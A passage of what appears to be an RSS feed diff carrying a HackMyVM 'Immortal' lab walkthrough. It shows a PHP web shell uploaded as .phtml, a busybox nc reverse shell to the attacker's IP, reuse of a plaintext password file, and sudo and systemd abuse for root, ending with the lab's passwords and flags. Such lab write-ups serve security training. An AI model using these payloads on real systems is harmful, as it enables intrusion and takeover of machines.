+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chat
+</span></span><span style="display:flex;"><span>important
+</span></span><span style="display:flex;"><span>tests
+</span></span></code></pre></div><p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/immortal/dir_web.png"></p>
+<hr>
+<h3 id="file-upload-vulnerability">File Upload Vulnerability</h3>
+<p>Inside the <code>chat</code> directory, I found several files containing messages.</p>
+<p><img alt="Chat directory" loading="lazy" src="/images/hmv/immortal/chat.png"></p>
+<p>While reviewing the contents, one of the files referenced an interesting page:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upload_an_incredible_message.php
+</span></span></code></pre></div><p><img alt="Chat messages" loading="lazy" src="/images/hmv/immortal/chat_messages.png"></p>
+<p>Opening this page revealed a file upload functionality.</p>
+<p><img alt="Upload page" loading="lazy" src="/images/hmv/immortal/weird_php.png"></p>
+<p>Since the application allowed users to upload files, I tested whether it properly restricted the uploaded file types.</p>
+<p>I first attempted to upload a simple PHP web shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">system</span>($_GET[<span style="color:#e6db74">&#39;cmd&#39;</span>]);
+</span></span><span style="display:flex;"><span><span style="color:#75715e">?&gt;</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span></code></pre></div><p>The upload was rejected when using the <code>.php</code> extension.</p>
+<p>I then tested several alternative PHP extensions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.php    ❌
+</span></span><span style="display:flex;"><span>.php5   ❌
+</span></span><span style="display:flex;"><span>.phtml  ✅
+</span></span></code></pre></div><p>The <code>.phtml</code> extension was accepted, showing that the application was only validating the file extension. No header or MIME type modification was required.</p>
+<p><img alt="Successful upload" loading="lazy" src="/images/hmv/immortal/suc_upload.png"></p>
+<p>The uploaded shell was accessible from:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.20/longlife17/chat/
+</span></span></code></pre></div><p><img alt="Uploaded shell" loading="lazy" src="/images/hmv/immortal/found_file.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After bypassing the upload restriction using the <code>.phtml</code> extension, I tested the uploaded shell to confirm remote command execution.</p>
+<p>Using <code>curl</code>, I executed a command through the uploaded file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl <span style="color:#e6db74">&#34;http://10.10.10.20/longlife17/chat/&lt;uploaded_file&gt;.phtml?cmd=id&#34;</span>
+</span></span></code></pre></div><p>The command executed successfully, confirming code execution on the target.</p>
+<p>I then attempted to obtain a reverse shell. The traditional nc -e method did not work on the target system.</p>
+<p>Since BusyBox was available, I used its implementation of nc, which supports the -e option.</p>
+<p>Reverse shell payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>busybox nc 10.10.10.2 <span style="color:#ae81ff">9001</span> -e sh
+</span></span></code></pre></div><p><img alt="Payload" loading="lazy" src="/images/hmv/immortal/nc_payload.png"></p>
+<p>After starting a listener on my machine, the reverse shell was received successfully.</p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/immortal/nc_shell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--drake">www-data → drake</h3>
+<p>After getting a shell as <code>www-data</code>, I started enumerating the system for possible privilege escalation paths.</p>
+<p>The first thing I checked was sudo permissions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, the command required a password, and the www-data account did not have one, so this path was not useful.</p>
+<p>I continued with manual enumeration of user directories to look for exposed files or credentials.</p>
+<p>The <code>david</code> home directory was inaccessible, but <code>drake</code>&rsquo;s home directory contained an unusual directory literally named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>...
+</span></span></code></pre></div><p><img alt="Weird directory" loading="lazy" src="/images/hmv/immortal/weird_dir.png"></p>
+<p>Inside it was a file named <code>pass.txt</code>.</p>
+<p><img alt="Passwords" loading="lazy" src="/images/hmv/immortal/passwds_drake.png"></p>
+<p>Contents:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>netflix : drake123
+</span></span><span style="display:flex;"><span>amazon : 123drake
+</span></span><span style="display:flex;"><span>shelldred : shell123dred (f4ns0nly)
+</span></span><span style="display:flex;"><span>system : kevcjnsgii
+</span></span><span style="display:flex;"><span>bank : myfavouritebank
+</span></span><span style="display:flex;"><span>nintendo : 123456
+</span></span></code></pre></div><p>The password stored for <code>system</code> successfully authenticated as <code>drake</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su drake
+</span></span></code></pre></div><p><img alt="Switch to drake" loading="lazy" src="/images/hmv/immortal/su_drake.png"></p>
+<hr>
+<h3 id="drake--eric">drake → eric</h3>
+<p>Checking sudo permissions revealed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><code>drake</code> was allowed to execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/immortal.py
+</span></span></code></pre></div><p>as user <code>eric</code>.</p>
+<p>The Python script was writable by <code>drake</code>, making it possible to modify its contents.</p>
+<p>I replaced the script with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;bash&#34;</span>)
+</span></span></code></pre></div><p>Executing the allowed command spawned a shell as <code>eric</code>.</p>
+<p><img alt="Eric shell" loading="lazy" src="/images/hmv/immortal/su_eric.png"></p>
+<hr>
+<h3 id="eric--root">eric → root</h3>
+<p>While enumerating <code>eric</code>&rsquo;s home directory, nothing useful was found.</p>
+<p><img alt="Eric home" loading="lazy" src="/images/hmv/immortal/eric_home.png"></p>
+<p>However, <code>sudo -l</code> revealed that <code>eric</code> could manage the <code>immortal.service</code> systemd unit.</p>
+<p>Inspecting the service file revealed that it executed a command controlled by the service configuration.</p>
+<p><img alt="Service file" loading="lazy" src="/images/hmv/immortal/unit_file.png"></p>
+<p>Using <code>systemctl edit</code>, I modified the service to execute commands that copied <code>/bin/bash</code> to <code>/tmp</code> and assigned the SUID bit.</p>
+<p>After starting the modified service, the SUID shell provided root access.</p>
+<p><img alt="Systemd exploit" loading="lazy" src="/images/hmv/immortal/unit_exp.png"></p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/immortal/root_shell.png"></p>
+<p>You can make it playful while keeping the walkthrough style:</p>
+<h2 id="immortality-formula">Immortality Formula</h2>
+<p>After obtaining a root shell, I checked the contents of the root directory.</p>
+<p>Among the files, I found something that looked important:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>immortal_formula.txt
+</span></span></code></pre></div><p>Naturally, after taking over an &ldquo;immortal&rdquo; machine, the first thing to do was check the secret formula.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat immortal_formula.txt
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>The formula for immortality is to live in someone else&#39;s mind.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Thank you very much for completing this machine, mortal person.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PD: Remember to eat healthy, drink plenty and sleep well.
+</span></span></code></pre></div><p>Sadly, no magic immortality formula was found. It was only a small message left by the author and had nothing to do with the exploitation path or privilege escalation.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Web:
+</span></span><span style="display:flex;"><span>password: santiago
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>drake:
+</span></span><span style="display:flex;"><span>password: kevcjnsgii
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:nothinglivesforever
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:fiNally1mMort4l
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
